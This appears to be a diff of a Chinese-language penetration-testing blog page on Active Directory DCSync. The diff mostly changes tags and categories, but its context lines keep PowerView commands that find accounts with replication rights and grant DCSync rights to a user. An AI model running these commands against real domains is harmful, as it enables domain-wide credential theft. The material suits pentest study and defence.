@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,DCSync," />
+    <meta name="keywords" content="域渗透,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -261,7 +261,7 @@
 
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">#导入PowerView.ps1  模块</span><br><span class="line">Import-Module  .\Powerview.ps1</span><br><span class="line">查询wtf.com 域中用户拥有DCSync权限的用户</span><br><span class="line">Find-InterestingDomainAcl -ResolveGUIDs | ?&#123;$_.ObjectAceType  -match &quot;DS-Replication-Get-Changes&quot;&#125;</span><br><span class="line">Find-InterestingDomainAcl -ResolveGUIDs | ?&#123;$_.ObjectAceType  -match &quot;Replicating Directory Changes&quot;&#125; </span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/066/image-20221130224525000.png" alt="image-20221130224525000"></p>
+<p><img src="/images/notes/064/image-20221130224525000.png" alt="image-20221130224525000"></p>
 <h3 id="写入DCSync权限"><a href="#写入DCSync权限" class="headerlink" title="写入DCSync权限"></a>写入DCSync权限</h3><p>powershell.exe 调用</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">对test用户写入DCSync权限</span><br><span class="line">Set-ExecutionPolicy Bypass -Scope Process</span><br><span class="line">import-module .\PowerView.ps1 </span><br><span class="line">Add-DomainObjectAcl -TargetIdentity &quot;DC=wtf,DC=com&quot; -PrincipalIdentity test -Rights DCSync -Verbose</span><br></pre></td></tr></table></figure>
 
@@ -320,12 +320,6 @@
           <span class="span--tag">
             <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
               #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/DCSync/">
-              #DCSync
             </a>
           </span>
           
